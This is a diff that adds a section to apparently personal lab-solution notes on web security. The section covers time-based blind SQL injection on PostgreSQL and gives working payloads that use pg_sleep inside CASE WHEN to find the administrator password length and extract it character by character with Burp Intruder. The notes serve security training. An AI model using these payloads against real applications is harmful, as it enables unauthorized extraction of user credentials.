@@ -105,6 +105,29 @@ TrackingId=xyz' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='a
 
 ---
 
+### Blind SQL injection with time delays and information retrieval
+
+**Methodology:** Blind SQLi on PostgreSQL with no visible difference, so use `pg_sleep()` as a time-based oracle inside a `CASE WHEN` — a 10s delay means the condition is true. Find the password length, then extract it char-by-char with `SUBSTRING()` + Intruder.
+
+**Payload(s):**
+
+Time-based oracle (10s delay = true):
+```
+TrackingId=x'%3BSELECT+CASE+WHEN+(1=1)+THEN+pg_sleep(10)+ELSE+pg_sleep(0)+END--
+```
+
+Password length (increase >1, >2, ... until no delay → 20):
+```
+TrackingId=x'%3BSELECT+CASE+WHEN+(username='administrator'+AND+LENGTH(password)>1)+THEN+pg_sleep(10)+ELSE+pg_sleep(0)+END+FROM+users--
+```
+
+Char-by-char with Intruder:
+```
+TrackingId=x'%3BSELECT+CASE+WHEN+(username='administrator'+AND+SUBSTRING(password,1,1)='§a§')+THEN+pg_sleep(10)+ELSE+pg_sleep(0)+END+FROM+users--
+```
+
+---
+
 ## Path traversal
 
 ### File path traversal, traversal sequences blocked with absolute path bypass
